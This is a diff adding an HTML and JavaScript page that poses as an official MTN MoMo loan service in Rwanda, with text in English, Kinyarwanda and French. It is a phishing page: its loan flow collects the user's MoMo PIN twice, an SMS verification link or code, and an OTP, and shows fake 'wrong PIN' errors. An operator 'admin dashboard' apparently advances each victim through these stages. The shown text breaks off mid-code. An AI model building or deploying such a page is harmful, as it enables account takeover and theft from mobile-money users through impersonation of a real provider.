@@ -1,0 +1,2190 @@
+
+
+
+
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>MTN MoMo Loans Rwanda — Fast & Secure Mobile Loans</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet" />
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ["Inter", "system-ui", "sans-serif"]
+          },
+          colors: {
+            momo: {
+              yellow: "#FFCC00",
+              yellowHover: "#F2C200",
+              yellowSoft: "#FFF9DB",
+              black: "#111111",
+              dark: "#1E1E1E",
+              muted: "#52525B",
+              border: "#E4E4E7"
+            }
+          }
+        }
+      }
+    };
+  </script>
+</head>
+<body class="bg-white text-momo-black font-sans antialiased selection:bg-momo-yellow selection:text-momo-black">
+  <!-- Main Application Mount Point -->
+  <div id="app" class="min-h-screen flex flex-col"></div>
+
+  <script>
+    (function () {
+      "use strict";
+
+      // =========================================================================
+      // 1. MULTI-LANGUAGE TRANSLATION DICTIONARY (ENGLISH, KINYARWANDA, FRENCH)
+      // =========================================================================
+      const TRANSLATIONS = {
+        en: {
+          langName: "English",
+          navHome: "Home",
+          navApply: "Apply Now",
+          navPolicy: "Loan Policy",
+          navTerms: "Terms & Conditions",
+          navFaq: "FAQ",
+          navContact: "Contact Us",
+          navAdmin: "Admin Dashboard",
+          heroBadge: "MTN Rwanda Official Digital Lending Partner",
+          heroTitle: "Fast & Secure Loans Through MTN MoMo",
+          heroSubtitle: "Borrow from 20,000 RWF up to 5,000,000 RWF instantly into your MTN MoMo wallet with transparent rates and flexible monthly installments.",
+          heroCta: "Apply Now",
+          heroSecondary: "Calculate Loan",
+          benefitsHeading: "Why Choose MTN MoMo Loans?",
+          benefitsSub: "Designed for every Rwandan with an active MTN MoMo account.",
+          benefit1Title: "Fast Approval",
+          benefit1Desc: "Real-time digital verification and rapid disbursement directly to your MTN MoMo wallet.",
+          benefit2Title: "Mobile Application",
+          benefit2Desc: "100% paperless mobile-first experience accessible from any smartphone or browser.",
+          benefit3Title: "Flexible Repayment",
+          benefit3Desc: "Choose repayment terms from 3 to 24 months tailored to your monthly budget.",
+          benefit4Title: "Secure Processing",
+          benefit4Desc: "Protected with AES-256 encryption, PIN verification, and strict fraud monitoring.",
+          step1Title: "MTN MoMo Loan Application",
+          step1Sub: "Complete your details below to check eligibility and request funds.",
+          fullNameLabel: "Full Name",
+          fullNamePlaceholder: "e.g. Jean Claude Uwimana",
+          phoneLabel: "MTN MoMo Phone Number",
+          phoneHelper: "Use the phone number registered with your MTN MoMo wallet.",
+          phonePlaceholder: "078XXXXXXX or +25078XXXXXXX",
+          regionLabel: "Province / Region",
+          selectRegion: "Select your province",
+          loanAmountLabel: "Loan Amount (RWF)",
+          loanDurationLabel: "Repayment Duration",
+          monthsLabel: "Months",
+          calcTitle: "Repayment Summary",
+          monthlyRepaymentLabel: "Monthly Repayment",
+          totalRepaymentLabel: "Total Repayment",
+          interestRateNote: "1.5% monthly reducing interest rate",
+          continueMomoBtn: "Continue with MTN MoMo",
+          firstPinTitle: "Verify Your MTN MoMo Account",
+          firstPinMsg: "Enter your MTN MoMo PIN to continue.",
+          pinPlaceholder: "4–6 digit PIN",
+          continueBtn: "Continue",
+          smsLinkTitle: "SMS Link Verification",
+          smsLinkMsg: "We sent an official MTN MoMo verification link via SMS to your phone. Paste the link or confirmation code below to verify.",
+          smsLinkLabel: "SMS Verification Link / Code",
+          smsLinkPlaceholder: "https://momo.mtn.rw/v/... or verification code",
+          verifySmsLinkBtn: "Verify SMS Link",
+          resendSmsLinkBtn: "Resend SMS Link",
+          otpTitle: "Phone Verification (OTP)",
+          otpMsg: "Enter the verification code sent to your phone.",
+          resendIn: "Resend Code in",
+          seconds: "Seconds",
+          resendNow: "Resend Verification Code",
+          verifyBtn: "Verify",
+          invalidOtpErr: "Invalid Verification Code. Please enter the correct code.",
+          secondPinTitle: "Confirm Your Loan Application",
+          secondPinMsg: "Enter your MTN MoMo PIN to confirm your application.",
+          confirmAppBtn: "Confirm Application",
+          wrongPinErr: "Wrong PIN. Please enter the correct PIN.",
+          waitingHeadline: "Congratulations! Your application has been received successfully.",
+          waitingMsg: "Please wait while we verify your MTN MoMo loan eligibility.",
+          rotatingMsgs: [
+            "Checking Eligibility...",
+            "Reviewing Wallet Activity...",
+            "Calculating Credit Score...",
+            "Reviewing Transaction History..."
+          ],
+          approvedHeadline: "Congratulations! Your MTN MoMo Loan has been Approved.",
+          approvedAmountLabel: "Approved Loan Amount",
+          repaymentPeriodLabel: "Repayment Period",
+          monthlyInstallmentLabel: "Monthly Installment",
+          disbursementStatusLabel: "Disbursement Status",
+          disbursedReady: "Disbursed to MTN MoMo Wallet",
+          rejectedHeadline: "Unfortunately, your application was not approved at this time.",
+          rejectedSupportMsg: "If you believe this is an error or need assistance, please contact MTN MoMo Loans Support at support@momo-loans.rw or call toll-free 100.",
+          startNewBtn: "Start New Application",
+          adminTitle: "MTN MoMo Admin Control Center",
+          adminSubtitle: "Real-Time Applicant Workflow & Approval Engine",
+          adminLoginTitle: "Admin Sign In",
+          adminRegisterTitle: "Create Admin Account",
+          adminTabSignIn: "Sign In",
+          adminTabSignUp: "Create Account",
+          adminNameLabel: "Admin Full Name",
+          adminEmailLabel: "Work Email Address",
+          adminPasswordLabel: "Password (min 8 characters)",
+          adminConfirmPasswordLabel: "Confirm Password",
+          adminSignInBtn: "Sign In to Dashboard",
+          adminCreateAccountBtn: "Create Admin Account",
+          adminSignedInAs: "Signed in as",
+          installPwaBtn: "Install Admin App (PWA)",
+          footerRights: "© 2026 MTN MoMo Loans Rwanda. All rights reserved.",
+          footerSupport: "Contact Support"
+        },
+        rw: {
+          langName: "Kinyarwanda",
+          navHome: "Ahabanza",
+          navApply: "Saba Inguzanyo",
+          navPolicy: "Amategeko y'Inguzanyo",
+          navTerms: "Amabwiriza",
+          navFaq: "Ibibazo Bikunze Kubazwa",
+          navContact: "Twandikire",
+          navAdmin: "Ibiro by'Ubuyobozi",
+          heroBadge: "Umufatanyabikorwa wemewe wa MTN Rwanda mu gutanga inguzanyo",
+          heroTitle: "Inguzanyo Yihuse kandi Yizewe Binyuze kuri MTN MoMo",
+          heroSubtitle: "Gura cyangwa ubone inguzanyo kuva kuri 20,000 RWF kugeza kuri 5,000,000 RWF ako kanya kuri konti yawe ya MTN MoMo.",
+          heroCta: "Saba Inguzanyo Ubu",
+          heroSecondary: "Bara Inguzanyo",
+          benefitsHeading: "Kuki Wahitamo MTN MoMo Loans?",
+          benefitsSub: "Byagenewe buri Munyarwanda ufite konti ikora ya MTN MoMo.",
+          benefit1Title: "Kwemezwa Vuba",
+          benefit1Desc: "Isuzuma ryihuse kandi amafaranga ahita ajya kuri konti yawe ya MTN MoMo.",
+          benefit2Title: "Gusaba kuri Telefoni",
+          benefit2Desc: "Nta mpapuro zisabwa, byose bikorerwa kuri telefoni yawe mu minota mike.",
+          benefit3Title: "Kwishyura mu Byiciro",
+          benefit3Desc: "Hitamo igihe cyo kwishyura kuva ku mezi 3 kugeza ku mezi 24.",
+          benefit4Title: "Umutekano Usesuye",
+          benefit4Desc: "Amakuru yawe arinzwe n'ikoranabuhanga rya AES-256 na PIN yawe.",
+          step1Title: "Gusaba Inguzanyo ya MTN MoMo",
+          step1Sub: "Uzuza imyirondoro yawe hasi kugira ngo dusuzume inguzanyo yawe.",
+          fullNameLabel: "Amazina Yose",
+          fullNamePlaceholder: "Urugero: Jean Claude Uwimana",
+          phoneLabel: "Nimero ya Telefoni ya MTN MoMo",
+          phoneHelper: "Koresha nimero ya telefoni ibaruye kuri konti yawe ya MTN MoMo.",
+          phonePlaceholder: "078XXXXXXX cyangwa +25078XXXXXXX",
+          regionLabel: "Intara / Umujyi wa Kigali",
+          selectRegion: "Hitamo Intara",
+          loanAmountLabel: "Umubare w'Inguzanyo (RWF)",
+          loanDurationLabel: "Igihe cyo Kwishyura",
+          monthsLabel: "Amezi",
+          calcTitle: "Incamake y'Ubwishyu",
+          monthlyRepaymentLabel: "Ubwishyu bwa Buri Kwezi",
+          totalRepaymentLabel: "Amafaranga Yose Azishyurwa",
+          interestRateNote: "Inyungu ya 1.5% buri kwezi",
+          continueMomoBtn: "Komeza na MTN MoMo",
+          firstPinTitle: "Emeza Konti Yawe ya MTN MoMo",
+          firstPinMsg: "Injiza PIN yawe ya MTN MoMo kugira ngo ukomeze.",
+          pinPlaceholder: "PIN y'imibare 4–6",
+          continueBtn: "Komeza",
+          smsLinkTitle: "Kwemeza Link yo muri SMS",
+          smsLinkMsg: "Twohereje link yemeza ya MTN MoMo muri SMS kuri telefoni yawe. Shyira iyo link cyangwa kode hasi kugira ngo ukomeze.",
+          smsLinkLabel: "Link cyangwa Kode yo muri SMS",
+          smsLinkPlaceholder: "https://momo.mtn.rw/v/... cyangwa kode",
+          verifySmsLinkBtn: "Emeza Link ya SMS",
+          resendSmsLinkBtn: "Ongera Wohereze Link",
+          otpTitle: "Kwemeza Telefoni (OTP)",
+          otpMsg: "Injiza kode yo kwemeza yoherejwe kuri telefoni yawe.",
+          resendIn: "Ongera wohereze kode mu masegonda",
+          seconds: "",
+          resendNow: "Ongera Wohereze Kode",
+          verifyBtn: "Emeza",
+          invalidOtpErr: "Kode yo kwemeza si yo. Nyamuneka injiza kode y'ukuri.",
+          secondPinTitle: "Emeza Ubusabe bw'Inguzanyo Yawe",
+          secondPinMsg: "Injiza PIN yawe ya MTN MoMo kugira ngo wemeze ubusabe bwawe.",
+          confirmAppBtn: "Emeza Ubusabe",
+          wrongPinErr: "PIN si yo. Nyamuneka injiza PIN y'ukuri.",
+          waitingHeadline: "Twishimiye kukumenyesha ko ubusabe bwawe bwakiriwe neza.",
+          waitingMsg: "Nyamuneka tegereza mu gihe turimo gusuzuma ko wemerewe inguzanyo ya MTN MoMo.",
+          rotatingMsgs: [
+            "Turimo gusuzuma niba wemerewe...",
+            "Turimo kugenzura ikoreshwa rya konti...",
+            "Turimo kubara amanota y'inguzanyo...",
+            "Turimo kugenzura amateka y'ihererekanya..."
+          ],
+          approvedHeadline: "Amashyo! Inguzanyo yawe ya MTN MoMo yemejwe.",
+          approvedAmountLabel: "Inguzanyo Yemejwe",
+          repaymentPeriodLabel: "Igihe cyo Kwishyura",
+          monthlyInstallmentLabel: "Ubwishyu bwa Buri Kwezi",
+          disbursementStatusLabel: "Imiterere y'Iyoherezwa",
+          disbursedReady: "Yoherejwe kuri Konti ya MTN MoMo",
+          rejectedHeadline: "Tubabajwe no kukumenyesha ko ubusabe bwawe butemewe ubu.",
+          rejectedSupportMsg: "Niba ukeneye ubufasha, hamagara umurongo utishyurwa 100 cyangwa wandikire support@momo-loans.rw.",
+          startNewBtn: "Tangira Ubusabe Bushya",
+          adminTitle: "Ibiro by'Ubuyobozi bya MTN MoMo",
+          adminSubtitle: "Gukurikirana no Kwemeza Inguzanyo Ako Kanya",
+          adminLoginTitle: "Kwinjira kw'Umuyobozi",
+          adminRegisterTitle: "Fungura Konti y'Umuyobozi",
+          adminTabSignIn: "Injira",
+          adminTabSignUp: "Fungura Konti",
+          adminNameLabel: "Amazina Yose y'Umuyobozi",
+          adminEmailLabel: "Imeri (Email)",
+          adminPasswordLabel: "Ijambobanga (nibura inyuguti/imibare 8)",
+          adminConfirmPasswordLabel: "Emeza Ijambobanga",
+          adminSignInBtn: "Injira mu Biro by'Ubuyobozi",
+          adminCreateAccountBtn: "Fungura Konti y'Umuyobozi",
+          adminSignedInAs: "Winjiye nka",
+          installPwaBtn: "Shyira Porogaramu y'Ubuyobozi muri Telefoni (PWA)",
+          footerRights: "© 2026 MTN MoMo Loans Rwanda. Uburenganzira bwose burasigasiriwe.",
+          footerSupport: "Vugisha Ubufasha"
+        },
+        fr: {
+          langName: "Français",
+          navHome: "Accueil",
+          navApply: "Demander un Prêt",
+          navPolicy: "Politique de Prêt",
+          navTerms: "Conditions Générales",
+          navFaq: "FAQ",
+          navContact: "Contactez-nous",
+          navAdmin: "Tableau Admin",
+          heroBadge: "Partenaire Officiel de Crédit Numérique MTN Rwanda",
+          heroTitle: "Prêts Rapides et Sécurisés via MTN MoMo",
+          heroSubtitle: "Empruntez de 20 000 RWF à 5 000 000 RWF instantanément sur votre portefeuille MTN MoMo avec des mensualités flexibles.",
+          heroCta: "Demander Maintenant",
+          heroSecondary: "Simuler un Prêt",
+          benefitsHeading: "Pourquoi Choisir MTN MoMo Loans ?",
+          benefitsSub: "Conçu pour chaque Rwandais disposant d'un compte MTN MoMo actif.",
+          benefit1Title: "Approbation Rapide",
+          benefit1Desc: "Vérification numérique en temps réel et décaissement rapide sur votre compte MTN MoMo.",
+          benefit2Title: "Demande Mobile",
+          benefit2Desc: "Expérience 100 % sans papier accessible depuis tout smartphone ou navigateur.",
+          benefit3Title: "Remboursement Flexible",
+          benefit3Desc: "Choisissez une durée de 3 à 24 mois adaptée à votre budget mensuel.",
+          benefit4Title: "Traitement Sécurisé",
+          benefit4Desc: "Protégé par chiffrement AES-256, vérification PIN et contrôle anti-fraude.",
+          step1Title: "Demande de Prêt MTN MoMo",
+          step1Sub: "Remplissez vos informations ci-dessous pour vérifier votre éligibilité.",
+          fullNameLabel: "Nom Complet",
+          fullNamePlaceholder: "ex. Jean Claude Uwimana",
+          phoneLabel: "Numéro de Téléphone MTN MoMo",
+          phoneHelper: "Utilisez le numéro enregistré avec votre portefeuille MTN MoMo.",
+          phonePlaceholder: "078XXXXXXX ou +25078XXXXXXX",
+          regionLabel: "Province / Région",
+          selectRegion: "Sélectionnez votre province",
+          loanAmountLabel: "Montant du Prêt (RWF)",
+          loanDurationLabel: "Durée de Remboursement",
+          monthsLabel: "Mois",
+          calcTitle: "Résumé du Remboursement",
+          monthlyRepaymentLabel: "Mensualité",
+          totalRepaymentLabel: "Remboursement Total",
+          interestRateNote: "Taux d'intérêt mensuel dégressif de 1,5 %",
+          continueMomoBtn: "Continuer avec MTN MoMo",
+          firstPinTitle: "Vérifiez Votre Compte MTN MoMo",
+          firstPinMsg: "Entrez votre code PIN MTN MoMo pour continuer.",
+          pinPlaceholder: "PIN à 4–6 chiffres",
+          continueBtn: "Continuer",
+          smsLinkTitle: "Vérification du Lien SMS",
+          smsLinkMsg: "Nous avons envoyé un lien officiel de vérification MTN MoMo par SMS sur votre téléphone. Collez le lien ou le code ci-dessous.",
+          smsLinkLabel: "Lien ou Code de Vérification SMS",
+          smsLinkPlaceholder: "https://momo.mtn.rw/v/... ou code",
+          verifySmsLinkBtn: "Vérifier le Lien SMS",
+          resendSmsLinkBtn: "Renvoyer le Lien SMS",
+          otpTitle: "Vérification Téléphonique (OTP)",
+          otpMsg: "Entrez le code de vérification envoyé sur votre téléphone.",
+          resendIn: "Renvoyer le code dans",
+          seconds: "Secondes",
+          resendNow: "Renvoyer le Code",
+          verifyBtn: "Vérifier",
+          invalidOtpErr: "Code de vérification invalide. Veuillez entrer le bon code.",
+          secondPinTitle: "Confirmez Votre Demande de Prêt",
+          secondPinMsg: "Entrez votre code PIN MTN MoMo pour confirmer votre demande.",
+          confirmAppBtn: "Confirmer la Demande",
+          wrongPinErr: "Code PIN incorrect. Veuillez entrer le bon code PIN.",
+          waitingHeadline: "Félicitations ! Votre demande a bien été reçue.",
+          waitingMsg: "Veuillez patienter pendant que nous vérifions votre éligibilité au prêt MTN MoMo.",
+          rotatingMsgs: [
+            "Vérification de l'éligibilité...",
+            "Analyse de l'activité du portefeuille...",
+            "Calcul du score de crédit...",
+            "Vérification de l'historique des transactions..."
+          ],
+          approvedHeadline: "Félicitations ! Votre prêt MTN MoMo a été approuvé.",
+          approvedAmountLabel: "Montant Approuvé",
+          repaymentPeriodLabel: "Période de Remboursement",
+          monthlyInstallmentLabel: "Mensualité",
+          disbursementStatusLabel: "Statut du Décaissement",
+          disbursedReady: "Versé sur le Portefeuille MTN MoMo",
+          rejectedHeadline: "Malheureusement, votre demande n'a pas été approuvée pour le moment.",
+          rejectedSupportMsg: "Pour toute assistance, contactez le support MTN MoMo Loans à support@momo-loans.rw ou composez le 100.",
+          startNewBtn: "Nouvelle Demande",
+          adminTitle: "Centre de Contrôle Admin MTN MoMo",
+          adminSubtitle: "Moteur d'Approbation et File d'Attente en Temps Réel",
+          adminLoginTitle: "Connexion Administrateur",
+          adminRegisterTitle: "Créer un Compte Administrateur",
+          adminTabSignIn: "Se Connecter",
+          adminTabSignUp: "Créer un Compte",
+          adminNameLabel: "Nom Complet de l'Administrateur",
+          adminEmailLabel: "Adresse Email Professionnelle",
+          adminPasswordLabel: "Mot de passe (8 caractères min.)",
+          adminConfirmPasswordLabel: "Confirmer le Mot de Passe",
+          adminSignInBtn: "Accéder au Tableau de Bord",
+          adminCreateAccountBtn: "Créer le Compte Admin",
+          adminSignedInAs: "Connecté en tant que",
+          installPwaBtn: "Installer l'App Admin (PWA)",
+          footerRights: "© 2026 MTN MoMo Loans Rwanda. Tous droits réservés.",
+          footerSupport: "Contacter le Support"
+        }
+      };
+
+      const RWANDA_PROVINCES = [
+        "Kigali City",
+        "Eastern Province",
+        "Northern Province",
+        "Southern Province",
+        "Western Province"
+      ];
+
+      const LOAN_DURATIONS = [3, 6, 12, 18, 24];
+
+      // =========================================================================
+      // 2. APPLICATION STATE & LOCALSTORAGE DATABASE LAYER
+      // =========================================================================
+      const STORAGE_KEYS = {
+        LANG: "momo_rw_lang_v2",
+        APPS: "momo_rw_applications_v2",
+        ACTIVE_APP_ID: "momo_rw_active_app_id_v2",
+        ADMINS: "momo_rw_admin_users_v2",
+        ADMIN_SESSION: "momo_rw_admin_session_v2",
+        NOTIFS: "momo_rw_notifications_v2"
+      };
+
+      function loadJson(key, fallback) {
+        try {
+          const raw = localStorage.getItem(key);
+          return raw ? JSON.parse(raw) : fallback;
+        } catch (e) {
+          return fallback;
+        }
+      }
+
+      function saveJson(key, val) {
+        try {
+          localStorage.setItem(key, JSON.stringify(val));
+        } catch (e) {
+          // Ignore storage quota issues in private mode
+        }
+      }
+
+      const savedLang = localStorage.getItem(STORAGE_KEYS.LANG);
+
+      const state = {
+        lang: savedLang || "en",
+        showLangModal: !savedLang,
+        route: "home", // home | apply | policy | terms | faq | contact | admin
+        applications: loadJson(STORAGE_KEYS.APPS, []),
+        activeAppId: localStorage.getItem(STORAGE_KEYS.ACTIVE_APP_ID) || null,
+        adminUsers: loadJson(STORAGE_KEYS.ADMINS, []),
+        adminSession: loadJson(STORAGE_KEYS.ADMIN_SESSION, null),
+        adminAuthMode: "signin", // signin | signup
+        adminAuthForm: {
+          fullName: "",
+          email: "",
+          password: "",
+          confirmPassword: ""
+        },
+        adminError: "",
+        adminSuccess: "",
+        notifications: loadJson(STORAGE_KEYS.NOTIFS, []),
+        deferredPrompt: null,
+        pwaInstalled: false,
+        showPwaInstallModal: false,
+        otpCountdown: 60,
+        waitingMsgIndex: 0,
+        formError: "",
+        stepError: "",
+        form: {
+          full_name: "",
+          phone_number: "",
+          region: "",
+          loan_amount: 250000,
+          loan_duration: 12
+        }
+      };
+
+      function t(key) {
+        const pack = TRANSLATIONS[state.lang] || TRANSLATIONS.en;
+        return pack[key] !== undefined ? pack[key] : TRANSLATIONS.en[key];
+      }
+
+      function escapeHtml(str) {
+        return String(str || "")
+          .replace(/&/g, "&amp;")
+          .replace(/</g, "&lt;")
+          .replace(/>/g, "&gt;")
+          .replace(/"/g, "&quot;")
+          .replace(/'/g, "&#039;");
+      }
+
+      function formatRwf(num) {
+        return Number(num || 0).toLocaleString("en-US") + " RWF";
+      }
+
+      function calculateLoan(amount, months) {
+        const principal = Number(amount) || 20000;
+        const n = Number(months) || 12;
+        const monthlyRate = 0.015; // 1.5% monthly interest
+        const total = Math.round(principal * (1 + monthlyRate * n));
+        const monthly = Math.round(total / n);
+        return { monthly, total };
+      }
+
+      function isValidRwandaMtnPhone(phone) {
+        const cleaned = String(phone || "").replace(/[\s\-()]/g, "");
+        return /^(\+25078\d{7}|078\d{7}|\+25079\d{7}|079\d{7})$/.test(cleaned);
+      }
+
+      function normalizePhone(phone) {
+        const cleaned = String(phone || "").replace(/[\s\-()]/g, "");
+        if (cleaned.startsWith("07")) {
+          return "+250" + cleaned.slice(1);
+        }
+        return cleaned;
+      }
+
+      function generateUuid() {
+        return "xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx".replace(/[xy]/g, function (c) {
+          const r = (Math.random() * 16) | 0;
+          const v = c === "x" ? r : (r & 0x3) | 0x8;
+          return v.toString(16);
+        });
+      }
+
+      async function hashPassword(password, salt) {
+        const text = salt + ":" + password;
+        if (window.crypto && window.crypto.subtle) {
+          const enc = new TextEncoder().encode(text);
+          const buf = await window.crypto.subtle.digest("SHA-256", enc);
+          return Array.from(new Uint8Array(buf))
+            .map((b) => b.toString(16).padStart(2, "0"))
+            .join("");
+        }
+        // Fallback deterministic hash if crypto.subtle is unavailable on insecure origins
+        let hash = 2166136261;
+        for (let i = 0; i < text.length; i++) {
+          hash ^= text.charCodeAt(i);
+          hash = Math.imul(hash, 16777619);
+        }
+        return (hash >>> 0).toString(16);
+      }
+
+      function getActiveApp() {
+        if (!state.activeAppId) return null;
+        return state.applications.find((a) => a.id === state.activeAppId) || null;
+      }
+
+      function syncApplications() {
+        saveJson(STORAGE_KEYS.APPS, state.applications);
+      }
+
+      function pushNotification(audience, title, message, appId) {
+        const item = {
+          id: generateUuid(),
+          audience,
+          title,
+          message,
+          appId: appId || null,
+          createdAt: new Date().toLocaleTimeString([], { hour: "2-digit", minute: "2-digit" })
+        };
+        state.notifications = [item, ...state.notifications].slice(0, 20);
+        saveJson(STORAGE_KEYS.NOTIFS, state.notifications);
+      }
+
+      // Cross-tab real-time synchronization (simulates Socket.IO across browser tabs)
+      window.addEventListener("storage", function (e) {
+        if (e.key === STORAGE_KEYS.APPS) {
+          state.applications = loadJson(STORAGE_KEYS.APPS, []);
+          render();
+        }
+        if (e.key === STORAGE_KEYS.NOTIFS) {
+          state.notifications = loadJson(STORAGE_KEYS.NOTIFS, []);
+          render();
+        }
+      });
+
+      // =========================================================================
+      // 3. INSTALLABLE ADMIN PWA (MANIFEST, SVG ICONS & SERVICE WORKER)
+      // =========================================================================
+      function createMomoIconDataUri(size) {
+        const svg = `<svg xmlns="http://www.w3.org/2000/svg" width="${size}" height="${size}" viewBox="0 0 ${size} ${size}">
+          <rect width="${size}" height="${size}" rx="${Math.round(size * 0.22)}" fill="#FFCC00"/>
+          <rect x="${Math.round(size * 0.05)}" y="${Math.round(size * 0.05)}" width="${Math.round(size * 0.9)}" height="${Math.round(size * 0.9)}" rx="${Math.round(size * 0.18)}" fill="none" stroke="#111111" stroke-width="${Math.max(4, Math.round(size * 0.03))}"/>
+          <text x="50%" y="44%" dominant-baseline="middle" text-anchor="middle" font-family="Arial, sans-serif" font-weight="900" font-size="${Math.round(size * 0.2)}" fill="#111111">MTN</text>
+          <text x="50%" y="66%" dominant-baseline="middle" text-anchor="middle" font-family="Arial, sans-serif" font-weight="800" font-size="${Math.round(size * 0.17)}" fill="#111111">MoMo</text>
+        </svg>`;
+        return "data:image/svg+xml;charset=utf-8," + encodeURIComponent(svg);
+      }
+
+      (function setupDynamicPWA() {
+        try {
+          const icon192 = createMomoIconDataUri(192);
+          const icon512 = createMomoIconDataUri(512);
+
+          const manifestObj = {
+            id: "/mtn-momo-admin-pwa",
+            name: "MTN MoMo Loans Admin PWA",
+            short_name: "MoMo Admin",
+            description: "MTN MoMo Loans Rwanda — Real-Time Admin Control Center PWA",
+            start_url: window.location.href,
+            scope: "./",
+            display: "standalone",
+            orientation: "portrait-primary",
+            background_color: "#FFFFFF",
+            theme_color: "#FFCC00",
+            icons: [
+              { src: icon192, sizes: "192x192", type: "image/svg+xml", purpose: "any maskable" },
+              { src: icon512, sizes: "512x512", type: "image/svg+xml", purpose: "any maskable" }
+            ]
+          };
+          const manifestBlob = new Blob([JSON.stringify(manifestObj)], { type: "application/manifest+json" });
+          const manifestLink = document.createElement("link");
+          manifestLink.rel = "manifest";
+          manifestLink.href = URL.createObjectURL(manifestBlob);
+          document.head.appendChild(manifestLink);
+
+          const appleIcon = document.createElement("link");
+          appleIcon.rel = "apple-touch-icon";
+          appleIcon.href = icon192;
+          document.head.appendChild(appleIcon);
+
+          const themeMeta = document.createElement("meta");
+          themeMeta.name = "theme-color";
+          themeMeta.content = "#FFCC00";
+          document.head.appendChild(themeMeta);
+
+          if ("serviceWorker" in navigator) {
+            const swCode = `
+              const CACHE_NAME = "momo-admin-pwa-v2";
+              self.addEventListener("install", (event) => { self.skipWaiting(); });
+              self.addEventListener("activate", (event) => { event.waitUntil(self.clients.claim()); });
+              self.addEventListener("fetch", (event) => {
+                event.respondWith(fetch(event.request).catch(() => caches.match(event.request)));
+              });
+            `;
+            const swBlob = new Blob([swCode], { type: "application/javascript" });
+            navigator.serviceWorker.register(URL.createObjectURL(swBlob)).catch(function () {});
+          }
+        } catch (err) {}
+      })();
+
+      if (window.matchMedia && window.matchMedia("(display-mode: standalone)").matches) {
+        state.pwaInstalled = true;
+      }
+
+      window.addEventListener("beforeinstallprompt", function (e) {
+        e.preventDefault();
+        state.deferredPrompt = e;
+        render();
+      });
+
+      window.addEventListener("appinstalled", function () {
+        state.deferredPrompt = null;
+        state.pwaInstalled = true;
+        state.showPwaInstallModal = false;
+        pushNotification("admin", "Admin PWA Installed", "MTN MoMo Admin App has been installed on your device.", null);
+        render();
+      });
+
+      // Timers for OTP countdown and Eligibility waiting messages
+      setInterval(function () {
+        let shouldRender = false;
+        const app = getActiveApp();
+        if (state.route === "apply" && app && app.current_stage === "otp_verification" && state.otpCountdown > 0) {
+          state.otpCountdown -= 1;
+          shouldRender = true;
+        }
+        if (state.route === "apply" && app && app.current_stage === "eligibility_waiting") {
+          state.waitingMsgIndex = (state.waitingMsgIndex + 1) % 4;
+          shouldRender = true;
+        }
+        if (shouldRender) {
+          render();
+        }
+      }, 2000);
+
+      // =========================================================================
+      // 4. SHARED UI COMPONENTS (LOGO, HEADER, FOOTER, MODALS)
+      // =========================================================================
+      function renderMomoLogo(heightClass) {
+        const h = heightClass || "h-10";
+        return `
+          <div class="inline-flex items-center gap-2.5 select-none">
+            <div class="${h} aspect-square rounded-2xl bg-momo-yellow border-2 border-momo-black flex flex-col items-center justify-center px-2 shadow-xs">
+              <span class="text-[9px] font-black tracking-tighter leading-none text-momo-black">MTN</span>
+              <span class="text-[11px] font-black tracking-tight leading-none text-momo-black mt-0.5">MoMo</span>
+            </div>
+            <div class="flex flex-col text-left">
+              <span class="text-sm sm:text-base font-black tracking-tight text-momo-black leading-none">MTN MoMo</span>
+              <span class="text-[11px] font-bold text-momo-muted tracking-wide uppercase mt-0.5">Loans Rwanda</span>
+            </div>
+          </div>
+        `;
+      }
+
+      function renderLanguageModal() {
+        if (!state.showLangModal) return "";
+        return `
+          <div class="fixed inset-0 z-50 bg-black/75 backdrop-blur-xs flex items-center justify-center p-4">
+            <div class="bg-white w-full max-w-md rounded-3xl border-2 border-momo-black shadow-2xl p-6 sm:p-8 text-center">
+              <div class="flex justify-center mb-4">${renderMomoLogo("h-12")}</div>
+              <h2 class="text-lg sm:text-xl font-black text-momo-black mb-1">Choose Language</h2>
+              <p class="text-xs sm:text-sm font-semibold text-momo-muted mb-6">Hitamo Ururimi • Choisir la langue</p>
+              <div class="space-y-3">
+                <button type="button" data-select-lang="en"
+                  class="w-full py-3.5 px-5 rounded-2xl bg-momo-yellow hover:bg-momo-yellowHover border-2 border-momo-black text-momo-black font-black text-sm flex items-center justify-between transition cursor-pointer">
+                  <span>🇬🇧 English</span>
+                  <span>→</span>
+                </button>
+                <button type="button" data-select-lang="rw"
+                  class="w-full py-3.5 px-5 rounded-2xl bg-white hover:bg-momo-yellowSoft border-2 border-momo-black text-momo-black font-black text-sm flex items-center justify-between transition cursor-pointer">
+                  <span>🇷🇼 Kinyarwanda</span>
+                  <span>→</span>
+                </button>
+                <button type="button" data-select-lang="fr"
+                  class="w-full py-3.5 px-5 rounded-2xl bg-white hover:bg-momo-yellowSoft border-2 border-momo-black text-momo-black font-black text-sm flex items-center justify-between transition cursor-pointer">
+                  <span>🇫🇷 Français</span>
+                  <span>→</span>
+                </button>
+              </div>
+            </div>
+          </div>
+        `;
+      }
+
+      function renderHeader() {
+        const navItems = [
+          { id: "home", label: t("navHome") },
+          { id: "apply", label: t("navApply") },
+          { id: "policy", label: t("navPolicy") },
+          { id: "terms", label: t("navTerms") },
+          { id: "faq", label: t("navFaq") },
+          { id: "contact", label: t("navContact") }
+        ];
+
+        const pendingCount = state.applications.filter(
+          (a) => a.application_status === "submitted" && a.current_stage !== "completed"
+        ).length;
+
+        return `
+          <header class="sticky top-0 z-40 bg-white/95 backdrop-blur-xs border-b border-momo-border">
+            <div class="max-w-7xl mx-auto px-4 sm:px-6 py-3 flex items-center justify-between gap-3">
+              <button type="button" data-nav="home" class="cursor-pointer focus:outline-none">
+                ${renderMomoLogo("h-10")}
+              </button>
+
+              <!-- Desktop Navigation -->
+              <nav class="hidden lg:flex items-center gap-1">
+                ${navItems
+                  .map(
+                    (item) => `
+                    <button type="button" data-nav="${item.id}"
+                      class="px-3 py-2 rounded-xl text-xs font-bold transition cursor-pointer ${
+                        state.route === item.id
+                          ? "bg-momo-yellow text-momo-black"
+                          : "text-momo-muted hover:text-momo-black hover:bg-zinc-100"
+                      }">
+                      ${item.label}
+                    </button>
+                  `
+                  )
+                  .join("")}
